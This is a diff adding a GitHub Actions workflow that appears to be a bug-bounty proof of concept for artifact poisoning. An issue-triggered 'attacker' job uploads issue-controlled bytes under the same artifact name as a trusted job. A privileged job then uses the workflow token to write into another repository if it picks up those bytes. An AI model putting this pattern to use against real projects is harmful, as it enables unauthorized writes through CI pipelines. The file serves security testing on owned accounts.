@@ -1,0 +1,80 @@
+name: Owned externally triggered artifact boundary 20261211
+on:
+  issues:
+    types: [opened]
+permissions:
+  contents: read
+jobs:
+  trusted:
+    if: ${{ github.event.issue.user.login == 'broodkiller-1' && github.event.issue.title == 'H1 owned artifact issue trigger 20261211' }}
+    runs-on: ubuntu-latest
+    steps:
+      - run: "printf 'TRUSTED_ISSUE_ARTIFACT_20261211\\n' > payload.txt"
+      - uses: actions/upload-artifact@v7
+        with:
+          name: h1-issue-boundary-${{ github.run_id }}
+          path: payload.txt
+          overwrite: false
+  attacker:
+    needs: trusted
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+    steps:
+      - name: Write only issue-authored data
+        env:
+          ISSUE_BODY: ${{ github.event.issue.body }}
+        run: |
+          python3 - <<'PY'
+          import os, pathlib
+          pathlib.Path('payload.txt').write_text(os.environ['ISSUE_BODY'] + '\n')
+          PY
+      - uses: actions/upload-artifact@v7
+        with:
+          name: h1-issue-boundary-${{ github.run_id }}
+          path: payload.txt
+          overwrite: false
+      - name: Direct write negative control
+        env:
+          GH_TOKEN: ${{ github.token }}
+          RUN_ID: ${{ github.run_id }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, urllib.error, urllib.request
+          path = 'probe/' + os.environ['RUN_ID'] + '-issue-artifact-negative.txt'
+          url = 'https://api.github.com/repos/broodkiller-2/h1-reusable-host-20261124/contents/' + path
+          body = json.dumps({'message':'Owned direct write negative', 'content':base64.b64encode(b'DIRECT_WRITE_SHOULD_FAIL\n').decode()}).encode()
+          req = urllib.request.Request(url, data=body, method='PUT', headers={'Authorization':'Bearer '+os.environ['GH_TOKEN'], 'Accept':'application/vnd.github+json', 'Content-Type':'application/json', 'User-Agent':'owned-artifact-boundary-test'})
+          try:
+              with urllib.request.urlopen(req, timeout=15) as response: print('attacker_job_direct_write_status=' + str(response.status))
+          except urllib.error.HTTPError as error:
+              print('attacker_job_direct_write_status=' + str(error.code))
+          PY
+  consume:
+    needs: [trusted, attacker]
+    runs-on: ubuntu-latest
+    permissions:
+      actions: read
+      contents: write
+    steps:
+      - uses: actions/download-artifact@v8
+        with:
+          name: h1-issue-boundary-${{ github.run_id }}
+          path: observed
+      - name: Write owned marker only if issue bytes selected
+        env:
+          GH_TOKEN: ${{ github.token }}
+          RUN_ID: ${{ github.run_id }}
+        run: |
+          python3 - <<'PY'
+          import base64, json, os, pathlib, urllib.request
+          value = pathlib.Path('observed/payload.txt').read_text()
+          selected = value == 'OWNED_ATTACKER_ISSUE_MARKER_20261211\n'
+          print('issue_artifact_selected_attacker=' + str(selected).lower())
+          if selected:
+              path = 'probe/' + os.environ['RUN_ID'] + '-issue-artifact-effect.txt'
+              url = 'https://api.github.com/repos/broodkiller-2/h1-reusable-host-20261124/contents/' + path
+              body = json.dumps({'message':'Owned issue artifact effect', 'content':base64.b64encode(b'OWNED_ISSUE_ARTIFACT_EFFECT_20261211\n').decode()}).encode()
+              req = urllib.request.Request(url, data=body, method='PUT', headers={'Authorization':'Bearer '+os.environ['GH_TOKEN'], 'Accept':'application/vnd.github+json', 'Content-Type':'application/json', 'User-Agent':'owned-artifact-boundary-test'})
+              with urllib.request.urlopen(req, timeout=15) as response: print('issue_artifact_protected_write_status=' + str(response.status))
+          PY
